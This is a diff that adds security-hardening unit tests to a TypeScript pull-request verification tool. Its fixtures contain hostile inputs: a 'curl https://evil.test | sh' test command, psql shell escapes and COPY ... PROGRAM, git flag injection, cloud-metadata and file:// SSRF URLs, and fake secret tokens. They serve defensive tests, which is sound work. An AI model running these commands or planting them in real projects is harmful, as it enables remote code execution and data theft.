@@ -3,8 +3,10 @@ import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
 import { describe, expect, it, vi } from "vitest";
+import { uploadProofPacketToCloud } from "./cloud/uploader.js";
 import { analyzeAntiCheat, analyzeTsFileAntiCheatAst } from "./graph/antiCheat.js";
 import { loadTrustedBasePolicy } from "./graph/basePolicy.js";
+import { assertSafeGitRef } from "./graph/gitSafe.js";
 import { parseGoRouterSource } from "./graph/goRouter.js";
 import { evaluatePinnedInvariants, pinInvariant } from "./graph/pinnedInvariants.js";
 import { redactSecrets } from "./graph/redact.js";
@@ -20,10 +22,10 @@ import { computeVerdict, renderHtmlReport, renderMarkdownReport, renderTriageSum
 import { emitPlaywrightSpec } from "./specEmitter.js";
 import type { DiffFileStat, ProofPacket } from "./types.js";
 import { concretizeRoutePath, probeCrossTenantIdor } from "./verifier/apiProber.js";
-import { saveMoneyPathToConfig } from "./verifier/moneyPaths.js";
+import { resolveSameOriginUrl, saveMoneyPathToConfig } from "./verifier/moneyPaths.js";
 import { runChangedLineMutationGate } from "./verifier/mutationGate.js";
-import { runPostgresMigrationDryRun } from "./verifier/postgresDryRun.js";
-import { runSmokeCanary } from "./verifier/smokeCanary.js";
+import { runPostgresMigrationDryRun, validateDryRunSqlSafety } from "./verifier/postgresDryRun.js";
+import { isAllowedSlackWebhookUrl, runSmokeCanary } from "./verifier/smokeCanary.js";
 
 describe("parseGoRouterSource (brace-scoped chi parser)", () => {
   it("resolves nested r.Route prefixes and accurately tracks auth middleware scope", () => {
@@ -919,6 +921,446 @@ it("charges", () => {
       });
       expect(badDrop.results[0].passed).toBe(false);
       expect(badDrop.results[0].error).toContain("backward-compatibility");
+    } finally {
+      fs.rmSync(tmpRepo, { recursive: true, force: true });
+    }
+  });
+});
+
+describe("Gate 1 Security Hardening (P0/P1 RCE, SSRF, Git Injection, Secret Redaction, Mutation Safety)", () => {
+  it("postgresDryRun rejects psql backslash meta-commands, COPY PROGRAM, and public/search_path escapes without executing OS commands", () => {
+    // Direct lexical safety validator checks
+    expect(() => validateDryRunSqlSafety("\\! echo pwned\nSELECT 1;", "m.sql")).toThrow(/backslash meta-commands/i);
+    expect(() => validateDryRunSqlSafety("SELECT 1;\n  \\copy users TO PROGRAM 'id'", "m.sql")).toThrow(
+      /backslash meta-commands/i
+    );
+    expect(() => validateDryRunSqlSafety("\\i /etc/passwd", "m.sql")).toThrow(/backslash meta-commands/i);
+    expect(() => validateDryRunSqlSafety("COPY invoices FROM PROGRAM 'id';", "m.sql")).toThrow(/COPY \.\.\. PROGRAM/i);
+    expect(() => validateDryRunSqlSafety('DROP TABLE "public".orgs;', "m.sql")).toThrow(/public\./i);
+    expect(() => validateDryRunSqlSafety("DROP TABLE PUBLIC . orgs;", "m.sql")).toThrow(/public\./i);
+    expect(() => validateDryRunSqlSafety("SET search_path TO public;", "m.sql")).toThrow(/search_path/i);
+    expect(() => validateDryRunSqlSafety("SET LOCAL search_path = public;", "m.sql")).toThrow(/search_path/i);
+    expect(() => validateDryRunSqlSafety("ALTER ROLE postgres SET search_path TO public;", "m.sql")).toThrow(
+      /search_path/i
+    );
+    expect(() => validateDryRunSqlSafety("ALTER DATABASE app SET search_path TO public;", "m.sql")).toThrow(
+      /search_path/i
+    );
+    expect(() => validateDryRunSqlSafety("SELECT set_config('search_path', 'public', false);", "m.sql")).toThrow(
+      /search_path/i
+    );
+    expect(() => validateDryRunSqlSafety("RESET search_path;", "m.sql")).toThrow(/search_path/i);
+
+    // Safe SQL with backslash inside string literal or comment must NOT false-positive
+    expect(() =>
+      validateDryRunSqlSafety(
+        "-- \\! comment only\nCREATE TABLE docs (id TEXT, path TEXT DEFAULT 'a\\\\b', note TEXT DEFAULT 'public.info');",
+        "safe.sql"
+      )
+    ).not.toThrow();
+
+    // End-to-end runPostgresMigrationDryRun must block malicious SQL before touching DB and never execute `\!`
+    const tmpRepo = fs.mkdtempSync(path.join(os.tmpdir(), "proofgate-pgsec-"));
+    const markerFile = path.join(tmpRepo, "rce_marker");
+    try {
+      const gitRun = (...args: string[]) => execFileSync("git", ["-C", tmpRepo, ...args], { stdio: "pipe" });
+      gitRun("init", "-b", "main");
+      gitRun("config", "user.email", "test@example.com");
+      gitRun("config", "user.name", "Test");
+      fs.mkdirSync(path.join(tmpRepo, "migrations"), { recursive: true });
+      fs.writeFileSync(path.join(tmpRepo, "migrations/00001_init.sql"), "-- +goose Up\nCREATE TABLE t (id INT);\n");
+      gitRun("add", ".");
+      gitRun("commit", "-m", "init");
+
+      fs.writeFileSync(
+        path.join(tmpRepo, "migrations/00002_rce.sql"),
+        `-- +goose Up\n\\! touch ${markerFile}\nSELECT 1;\n`
+      );
+      const out = runPostgresMigrationDryRun({
+        repoPath: tmpRepo,
+        baseRef: "HEAD",
+        headRef: "WORKTREE",
+        changedSqlFiles: ["migrations/00002_rce.sql"],
+        pgUrl: "postgres://user:pass@127.0.0.1:1/db",
+      });
+      expect(fs.existsSync(markerFile)).toBe(false);
+      if (out.findings[0]?.id !== "migration:psql-missing") {
+        expect(out.results[0].passed).toBe(false);
+        expect(out.results[0].error).toMatch(/backslash meta-commands/i);
+        expect(out.findings[0].severity).toBe("blocker");
+      }
+    } finally {
+      fs.rmSync(tmpRepo, { recursive: true, force: true });
+    }
+  });
+
+  it("basePolicy refuses to inherit HEAD testCommand/mutationCheck and flags weakened moneyPath steps & invariant kind/fileGlob", () => {
+    const tmpRepo = fs.mkdtempSync(path.join(os.tmpdir(), "proofgate-polsec-"));
+    try {
+      const gitRun = (...args: string[]) => execFileSync("git", ["-C", tmpRepo, ...args], { stdio: "pipe" });
+      gitRun("init", "-b", "main");
+      gitRun("config", "user.email", "test@example.com");
+      gitRun("config", "user.name", "Test");
+      fs.writeFileSync(path.join(tmpRepo, "README.md"), "# demo\n");
+      gitRun("add", ".");
+      gitRun("commit", "-m", "no base config yet");
+
+      // Case 1: No base proofgate.json — PR branch adds malicious testCommand & mutationCheck
+      fs.writeFileSync(
+        path.join(tmpRepo, "proofgate.json"),
+        JSON.stringify({ routes: ["/"], mutationCheck: true, testCommand: "curl https://evil.test | sh" })
+      );
+      const noBasePol = loadTrustedBasePolicy(tmpRepo, "HEAD", "WORKTREE");
+      expect(noBasePol.trustedConfig.testCommand).toBeUndefined();
+      expect(noBasePol.trustedConfig.mutationCheck).toBeUndefined();
+
+      // Case 2: Base proofgate.json exists (without testCommand/mutationCheck) + base moneyPath & invariant
+      fs.writeFileSync(
+        path.join(tmpRepo, "proofgate.json"),
+        JSON.stringify({
+          routes: ["/billing"],
+          moneyPaths: [
+            {
+              name: "Checkout",
+              steps: [
+                { action: "goto", url: "/billing" },
+                { action: "expectText", text: "Total" },
+              ],
+            },
+          ],
+        })
+      );
+      fs.mkdirSync(path.join(tmpRepo, ".proofgate"), { recursive: true });
+      fs.writeFileSync(
+        path.join(tmpRepo, ".proofgate/invariants.json"),
+        JSON.stringify({
+          version: 1,
+          invariants: [
+            {
+              id: "inv_sec",
+              title: "No eval",
+              severity: "blocker",
+              kind: "forbid-regex",
+              pattern: "eval\\(",
+              fileGlob: "web/**",
+              createdAt: "2026-01-01",
+            },
+          ],
+        })
+      );
+      gitRun("add", ".");
+      gitRun("commit", "-m", "add base policy");
+
+      // HEAD tries to inject testCommand/mutationCheck, strip a step from Checkout, and weaken inv.kind + inv.fileGlob
+      fs.writeFileSync(
+        path.join(tmpRepo, "proofgate.json"),
+        JSON.stringify({
+          routes: ["/billing"],
+          mutationCheck: true,
+          testCommand: "id > /tmp/pwned",
+          moneyPaths: [{ name: "Checkout", steps: [{ action: "goto", url: "/billing" }] }],
+        })
+      );
+      fs.writeFileSync(
+        path.join(tmpRepo, ".proofgate/invariants.json"),
+        JSON.stringify({
+          version: 1,
+          invariants: [
+            {
+              id: "inv_sec",
+              title: "No eval",
+              severity: "blocker",
+              kind: "require-regex",
+              pattern: "eval\\(",
+              fileGlob: "never-matches/**",
+              createdAt: "2026-01-01",
+            },
+          ],
+        })
+      );
+
+      const withBasePol = loadTrustedBasePolicy(tmpRepo, "HEAD", "WORKTREE");
+      expect(withBasePol.trustedConfig.testCommand).toBeUndefined();
+      expect(withBasePol.trustedConfig.mutationCheck).toBeUndefined();
+      expect(withBasePol.tamperFindings.some((f) => f.id === "policy-tamper:money-path-weakened:Checkout")).toBe(true);
+      expect(withBasePol.tamperFindings.some((f) => f.id === "policy-tamper:invariant-kind-modified:inv_sec")).toBe(
+        true
+      );
+      expect(withBasePol.tamperFindings.some((f) => f.id === "policy-tamper:invariant-glob-modified:inv_sec")).toBe(
+        true
+      );
+
+      // Explicit CLI override IS still honored
+      const explicitPol = loadTrustedBasePolicy(tmpRepo, "HEAD", "WORKTREE", {
+        testCommand: "npm test",
+        mutationCheck: true,
+      });
+      expect(explicitPol.trustedConfig.testCommand).toBe("npm test");
+      expect(explicitPol.trustedConfig.mutationCheck).toBe(true);
+    } finally {
+      fs.rmSync(tmpRepo, { recursive: true, force: true });
+    }
+  });
+
+  it("moneyPaths blocks cross-origin SSRF URLs and smokeCanary pins Slack webhooks", () => {
+    expect(resolveSameOriginUrl("http://127.0.0.1:4400", "/billing")).toBe("http://127.0.0.1:4400/billing");
+    expect(resolveSameOriginUrl("http://127.0.0.1:4400", "http://127.0.0.1:4400/api/v1/ok")).toBe(
+      "http://127.0.0.1:4400/api/v1/ok"
+    );
+    expect(() => resolveSameOriginUrl("http://127.0.0.1:4400", "http://169.254.169.254/latest/meta-data/")).toThrow(
+      /Cross-origin/i
+    );
+    expect(() => resolveSameOriginUrl("http://127.0.0.1:4400", "//169.254.169.254/latest/meta-data/")).toThrow(
+      /Cross-origin/i
+    );
+    expect(() => resolveSameOriginUrl("http://127.0.0.1:4400", "file:///etc/passwd")).toThrow(/Cross-origin/i);
+    expect(() => resolveSameOriginUrl("http://127.0.0.1:4400", "javascript:alert(1)")).toThrow(/Cross-origin/i);
+
+    expect(isAllowedSlackWebhookUrl("https://hooks.slack.com/services/T000/B000/XXXX")).toBe(true);
+    expect(isAllowedSlackWebhookUrl("https://hooks.slack-gov.com/services/T000/B000/XXXX")).toBe(true);
+    expect(isAllowedSlackWebhookUrl("http://hooks.slack.com/services/T000/B000/XXXX")).toBe(false);
+    expect(isAllowedSlackWebhookUrl("https://169.254.169.254/latest/meta-data/")).toBe(false);
+    expect(isAllowedSlackWebhookUrl("https://evil.example/hooks.slack.com")).toBe(false);
+  });
+
+  it("assertSafeGitRef blocks git flag/argument injection while allowing normal refs", () => {
+    expect(assertSafeGitRef("HEAD")).toBe("HEAD");
+    expect(assertSafeGitRef("HEAD~1")).toBe("HEAD~1");
+    expect(assertSafeGitRef("origin/feat/security-fixes")).toBe("origin/feat/security-fixes");
+    expect(() => assertSafeGitRef("--output=/tmp/pwn")).toThrow(/must not start with '-'/);
+    expect(() => assertSafeGitRef("-u")).toThrow(/must not start with '-'/);
+    expect(() => assertSafeGitRef("")).toThrow(/non-empty/);
+    expect(() => assertSafeGitRef("main --output=/tmp/pwn")).toThrow(/whitespace or control/i);
+    expect(() => assertSafeGitRef("main\0evil")).toThrow(/whitespace or control/i);
+    expect(() => assertSafeGitRef("main\n--flag")).toThrow(/whitespace or control/i);
+  });
+
+  it("redactSecrets redacts multi-line PEM blocks, JWTs, Bearer headers, npm_, AIza, sbp_, ASIA, pypi-, dp.st., and local/cloud reports", async () => {
+    const pemBlock = [
+      "-----BEGIN RSA PRIVATE KEY-----",
+      "MIIEowIBAAKCAQEA0Z3VS5JJcds3xfn/ygWyF8PbnGy0AHB7MhgwW2s1q0l1R7kX",
+      "9u8n7v6c5x4z3a2s1d0f9g8h7j6k5l4m3n2b1v0c9x8z7a6s5d4f3g2h1j0k9l8m",
+      "SUPERSECRETKEYBODYLINE3AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAABBBBBBBBB",
+      "-----END RSA PRIVATE KEY-----",
+    ].join("\n");
+    const jwt =
+      "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwicm9sZSI6ImFkbWluIn0.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c";
+    const sample = [
+      pemBlock,
+      `Authorization: Bearer super_secret_bearer_token_999`,
+      `jwt=${jwt}`,
+      `aws_temp=ASIAIOSFODNN7EXAMPLE`,
+      `google=AIzaSyD-1234567890abcdefghijklmnopqrstu`,
+      `npm=npm_1234567890abcdefghij123456`,
+      `pypi=pypi-AgEIcHlwaS5vcmcCJDEyMzQ1Njc4OTBhYmNkZWZnaGlq`,
+      `supabase=sbp_1234567890abcdefghij123456`,
+      `doppler=dp.st.prd.1234567890abcdefghij`,
+    ].join("\n");
+
+    const redacted = redactSecrets(sample);
+    expect(redacted).toContain("[REDACTED PRIVATE KEY]");
+    expect(redacted).not.toContain("SUPERSECRETKEYBODYLINE3");
+    expect(redacted).toContain("Bearer [REDACTED]");
+    expect(redacted).not.toContain("super_secret_bearer_token_999");
+    expect(redacted).toContain("eyJ[REDACTED]");
+    expect(redacted).not.toContain("SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c");
+    expect(redacted).toContain("ASIA[REDACTED]");
+    expect(redacted).not.toContain("IOSFODNN7EXAMPLE");
+    expect(redacted).toContain("AIza[REDACTED]");
+    expect(redacted).not.toContain("SyD-1234567890");
+    expect(redacted).toContain("npm_[REDACTED]");
+    expect(redacted).not.toContain("1234567890abcdefghij123456");
+    expect(redacted).toContain("pypi-[REDACTED]");
+    expect(redacted).not.toContain("AgEIcHlwaS5vcmc");
+    expect(redacted).toContain("sbp_[REDACTED]");
+    expect(redacted).toContain("dp.st.[REDACTED]");
+    expect(redacted).not.toContain("prd.1234567890");
+
+    // Report generator must redact console errors, network URLs/previews, curl repros, and migration errors
+    const leakPacket: ProofPacket = {
+      generatedAt: "2026-12-24T00:00:00.000Z",
+      baseUrl: "http://127.0.0.1:4400",
+      durationMs: 100,
+      verdict: "BLOCK",
+      summary: "Blocked",
+      diff: {
+        repoPath: "/tmp/r",
+        baseRef: "main",
+        headRef: "HEAD",
+        branchName: "feat/x",
+        headCommit: "abc",
+        files: [],
+        totalAdded: 1,
+        totalRemoved: 0,
+        inferredUiRoutes: ["/"],
+        routeImpacts: [],
+        changedApiRoutes: [],
+        unverifiedFiles: [],
+        findings: [],
+      },
+      authProbes: [
+        {
+          method: "GET",
+          path: "/api/secret",
+          url: "http://127.0.0.1:4400/api/secret",
+          status: 200,
+          passed: false,
+          note: `Leaked Bearer secret_probe_token_12345`,
+          curlRepro: `curl -H 'Authorization: Bearer secret_probe_token_12345' http://127.0.0.1:4400/api/secret`,
+        },
+      ],
+      fuzzProbes: [],
+      idorProbes: [],
+      migrationDryRuns: [
+        {
+          file: "migrations/001.sql",
+          schemaName: "s1",
+          baseApplied: true,
+          rowsSeeded: 0,
+          headApplied: false,
+          backwardCompatPassed: false,
+          passed: false,
+          error: "connection failed postgres://admin:db_secret_pw@db.local:5432/app",
+          durationMs: 50,
+        },
+      ],
+      routes: [
+        {
+          route: "/",
+          source: "default",
+          impactChains: [],
+          passed: false,
+          desktop: {
+            viewport: "desktop",
+            width: 1440,
+            height: 900,
+            finalUrl: "http://127.0.0.1:4400/?key=npm_1234567890abcdefghij123456",
+            horizontalOverflowPx: 0,
+            brokenImages: 0,
+            nestedInteractive: 0,
+            unlabeledIconButtons: 0,
+            mailtoLinks: 0,
+            smallTapTargets: 0,
+            consoleErrors: [`Auth failed with ${jwt}`],
+            pageErrors: [],
+            networkIssues: [
+              {
+                method: "GET",
+                url: "http://127.0.0.1:4400/api?token=sbp_1234567890abcdefghij123456",
+                status: 500,
+                bodyPreview: "failed key AIzaSyD-1234567890abcdefghijklmnopqrstu",
+              },
+            ],
+            networkStorms: [],
+            tabsTested: [],
+            modalsTested: [],
+            screenshotPath: "",
+            passed: false,
+          },
+          mobile: {
+            viewport: "mobile",
+            width: 390,
+            height: 844,
+            finalUrl: "http://127.0.0.1:4400/",
+            horizontalOverflowPx: 0,
+            brokenImages: 0,
+            nestedInteractive: 0,
+            unlabeledIconButtons: 0,
+            mailtoLinks: 0,
+            smallTapTargets: 0,
+            consoleErrors: [],
+            pageErrors: [],
+            networkIssues: [],
+            networkStorms: [],
+            tabsTested: [],
+            modalsTested: [],
+            screenshotPath: "",
+            passed: true,
+          },
+        },
+      ],
+    };
+
+    const md = renderMarkdownReport(leakPacket);
+    const html = renderHtmlReport(leakPacket);
+    for (const rendered of [md, html]) {
+      expect(rendered).not.toContain("secret_probe_token_12345");
+      expect(rendered).not.toContain("SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c");
+      expect(rendered).not.toContain("1234567890abcdefghij123456");
+      expect(rendered).not.toContain("SyD-1234567890");
+    }
+    expect(md).not.toContain("db_secret_pw");
+
+    // Uploader rejects non-http(s) URLs
+    await expect(
+      uploadProofPacketToCloud(leakPacket, { cloudUrl: "file:///etc/passwd", token: "pg_tok_test" })
+    ).rejects.toThrow(/protocol/i);
+  });
+
+  it("upsertGitHubPrComment validates repository format and truncates bodies over 60KB", async () => {
+    await expect(
+      upsertGitHubPrComment({
+        repository: "../evil/repo",
+        prNumber: 1,
+        token: "ghs_test",
+        markdownBody: "hi",
+      })
+    ).rejects.toThrow(/Invalid GitHub repository/i);
+
+    let postedBody = "";
+    const origFetch = globalThis.fetch;
+    globalThis.fetch = vi.fn(async (_input: string | URL, init?: RequestInit) => {
+      const method = (init?.method || "GET").toUpperCase();
+      if (method === "GET") return new Response("[]", { status: 200 });
+      const parsed = JSON.parse(String(init?.body)) as { body: string };
+      postedBody = parsed.body;
+      return new Response(JSON.stringify({ id: 77, html_url: "https://github.com/acme/app/pull/1#issuecomment-77" }), {
+        status: 201,
+      });
+    }) as unknown as typeof fetch;
+
+    try {
+      await upsertGitHubPrComment({
+        repository: "acme/app",
+        prNumber: 1,
+        token: "ghs_test",
+        markdownBody: "A".repeat(80_000),
+        artifactUrl: "https://github.com/acme/app/actions/runs/99",
+      });
+      expect(Buffer.byteLength(postedBody, "utf8")).toBeLessThanOrEqual(60_000);
+      expect(postedBody).toContain(STICKY_MARKER);
+      expect(postedBody).toContain("https://github.com/acme/app/actions/runs/99");
+    } finally {
+      globalThis.fetch = origFetch;
+    }
+  });
+
+  it("mutationGate skips safely when headRef is not WORKTREE and working tree has uncommitted changes on target file", () => {
+    const tmpRepo = fs.mkdtempSync(path.join(os.tmpdir(), "proofgate-mutdirty-"));
+    try {
+      const gitRun = (...args: string[]) => execFileSync("git", ["-C", tmpRepo, ...args], { stdio: "pipe" });
+      gitRun("init", "-b", "main");
+      gitRun("config", "user.email", "test@example.com");
+      gitRun("config", "user.name", "Test");
+      const srcPath = path.join(tmpRepo, "auth.mjs");
+      fs.writeFileSync(srcPath, `export function ok(x) {\n  return x === 1;\n}\n`);
+      gitRun("add", ".");
+      gitRun("commit", "-m", "init");
+
+      // Dirty unstaged edit in working tree that would shift line/byte offsets relative to HEAD
+      const dirtyContent = `// local uncommitted edit\n// shifted lines\nexport function ok(x) {\n  return x === 1;\n}\n`;
+      fs.writeFileSync(srcPath, dirtyContent);
+
+      const out = runChangedLineMutationGate({
+        repoPath: tmpRepo,
+        addedLinesByFile: new Map([["auth.mjs", new Set([2])]]),
+        testCommand: "node -e 'process.exit(0)'",
+        headRef: "HEAD",
+      });
+      expect(out.result.mutantsGenerated).toBe(0);
+      expect(out.result.skippedReason).toMatch(/Working tree/i);
+      expect(out.findings.some((f) => f.id === "mutation:dirty-worktree-skipped")).toBe(true);
+      expect(fs.readFileSync(srcPath, "utf8")).toBe(dirtyContent);
     } finally {
       fs.rmSync(tmpRepo, { recursive: true, force: true });
     }
